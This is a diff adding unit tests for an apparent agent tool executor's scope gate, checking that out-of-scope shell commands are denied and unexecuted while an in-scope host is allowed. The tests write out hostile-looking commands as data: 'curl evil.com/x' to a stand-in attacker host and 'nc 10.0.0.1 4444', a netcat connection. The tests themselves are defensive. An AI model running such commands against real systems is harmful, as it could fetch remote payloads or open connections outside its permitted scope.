@@ -78,3 +78,22 @@ def test_mcp_unknown_tool_with_bridge_returns_error():
     b = _FakeBridge()
     ex = ToolExecutor(_gate(), mcp_bridge=b, shell_exec=lambda c: "x")
     assert ex.execute("mcp__nope__x", {}).startswith("ERROR")
+
+
+def test_shell_denies_bare_out_of_scope_host():
+    calls = []
+    ex = ToolExecutor(_gate(), shell_exec=lambda c: calls.append(c) or "RAN")
+    out = ex.execute("shell", {"command": "curl evil.com/x"})    # NO scheme
+    assert out.startswith("DENIED")
+    assert "evil.com" in out
+    assert calls == []                                            # never executed
+
+
+def test_shell_denies_bare_out_of_scope_ip():
+    ex = ToolExecutor(_gate(), shell_exec=lambda c: "RAN")
+    assert ex.execute("shell", {"command": "nc 10.0.0.1 4444"}).startswith("DENIED")
+
+
+def test_shell_allows_bare_in_scope_host():
+    ex = ToolExecutor(_gate(), shell_exec=lambda c: "RAN:" + c)
+    assert ex.execute("shell", {"command": "curl api.t.com/x"}) == "RAN:curl api.t.com/x"
